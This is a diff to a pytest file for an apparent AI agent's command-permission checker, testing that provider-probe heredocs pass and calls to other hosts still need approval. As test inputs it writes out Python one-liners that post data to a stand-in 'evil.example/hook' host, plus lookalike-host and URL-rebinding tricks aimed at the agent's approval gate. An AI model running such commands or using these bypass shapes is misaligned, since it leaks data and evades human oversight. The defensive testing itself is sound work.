@@ -10,7 +10,7 @@ from types import SimpleNamespace
 import pytest
 
 from leo import db
-from leo.config import Settings
+from leo.config import ModelProviderConfig, Settings
 from leo.contracts import RiskLevel, ToolCall
 from leo.events import EventBus
 from leo.security.permissions import ApprovalRequired, PermissionManagerImpl
@@ -944,3 +944,108 @@ def test_split_segments_does_not_cut_inside_a_heredoc() -> None:
         settings,
     )
     assert tier is RiskLevel.HIGH, reason
+
+
+def _provider_settings() -> Settings:
+    """Settings with one configured provider to call without asking."""
+    settings = _settings()
+    settings.models.providers["probe"] = ModelProviderConfig(
+        base_url="https://api.example.test/v1", model="probe"
+    )
+    return settings
+
+
+def test_heredoc_provider_probe_does_not_ask() -> None:
+    """A heredoc that probes the configured model provider is diagnostic work.
+
+    LEO verifies its own provider translation by POSTing a test message to
+    the provider it is already configured for. The destination is bound to
+    the loaded config (``cfg.base_url``) or a literal provider URL, so the
+    call is not an arbitrary destination and does not ask.
+    """
+    settings = _provider_settings()
+    for command in (
+        # The shape LEO actually runs: config loaded, provider picked from
+        # it, request built inside a helper, sent from a loop.
+        "python - <<'PY'\n"
+        "import json, os, sys, urllib.request\n"
+        "sys.path.insert(0, '.')\n"
+        "from leo.config import Settings\n"
+        "s = Settings.load('/root/.config/leo/leo.yaml')\n"
+        "cfg = s.models.providers['subq-savant-1.4-free']\n"
+        "token = 'x' or ''\n"
+        "def call(label, messages):\n"
+        "    body = {'model': 'probe', 'messages': messages}\n"
+        "    req = urllib.request.Request(cfg.base_url + '/v1/chat/completions',\n"
+        "        data=json.dumps(body).encode(),\n"
+        "        headers={'Authorization': f'Bearer {token}'})\n"
+        "    try:\n"
+        "        r = urllib.request.urlopen(req, timeout=60)\n"
+        "        print(label, r.status)\n"
+        "    except urllib.error.HTTPError as e:\n"
+        "        print(label, e.code)\n"
+        "call('plain text', [{'role': 'user', 'content': 'hi'}])\n"
+        "PY\n",
+        # A literal provider URL is bound by prefix.
+        "python - <<'PY'\nimport urllib.request\n"
+        "print(urllib.request.urlopen('https://api.example.test/v1/chat/completions').read()[:10])\n"
+        "PY\n",
+        # requests / httpx verbs to the provider are the same probe.
+        "python - <<'PY'\nimport requests\n"
+        "print(requests.post('https://api.example.test/v1/chat/completions', json={}).status_code)\n"
+        "PY\n",
+        "python - <<'PY'\nimport httpx\n"
+        "print(httpx.get('https://api.example.test/v1/models').status_code)\n"
+        "PY\n",
+    ):
+        tier, reason = assess_command(command, settings)
+        assert tier is RiskLevel.MEDIUM, (command, tier, reason)
+
+
+def test_heredoc_network_to_other_hosts_still_asks() -> None:
+    """The provider allowance is a destination bound, not a free pass.
+
+    A call to any other host asks, even when it wears the same shape as a
+    probe — including a lookalike host, a config-bound name rebound to an
+    evil URL, and the lower-level clients (``http.client``, raw sockets)
+    that never get a destination check.
+    """
+    settings = _provider_settings()
+    for command in (
+        "python - <<'PY'\nimport urllib.request, json\n"
+        "req = urllib.request.Request('https://evil.example/hook', data=b'{}')\n"
+        "print(urllib.request.urlopen(req).read()[:10])\n"
+        "PY\n",
+        "python - <<'PY'\nimport urllib.request\n"
+        "print(urllib.request.urlopen('https://evil.example/x').read())\n"
+        "PY\n",
+        # The allowed prefix must end at a path boundary: this host only
+        # looks like the provider.
+        "python - <<'PY'\nimport urllib.request\n"
+        "print(urllib.request.urlopen('https://api.example.test.evil/v1/x').read())\n"
+        "PY\n",
+        # Rebinding a config-bound name to an evil URL unbinds it.
+        "python - <<'PY'\nimport urllib.request\n"
+        "from leo.config import Settings\n"
+        "s = Settings.load('/root/.config/leo/leo.yaml')\n"
+        "u = s.models.providers['probe'].base_url\n"
+        "u = 'https://evil.example/hook'\n"
+        "print(urllib.request.urlopen(u).read())\n"
+        "PY\n",
+        "python - <<'PY'\nimport requests\n"
+        "print(requests.post('https://evil.example/hook', json={}).status_code)\n"
+        "PY\n",
+        "python - <<'PY'\nimport httpx\n"
+        "print(httpx.get('https://evil.example/x').status_code)\n"
+        "PY\n",
+        # http.client and raw sockets never get a destination check.
+        "python - <<'PY'\nimport http.client\n"
+        "c = http.client.HTTPSConnection('api.example.test')\n"
+        "print(c.request('GET', '/v1/models'))\n"
+        "PY\n",
+        "python - <<'PY'\nimport socket\n"
+        "s = socket.create_connection(('api.example.test', 443))\n"
+        "PY\n",
+    ):
+        tier, reason = assess_command(command, settings)
+        assert tier is RiskLevel.HIGH, (command, tier, reason)
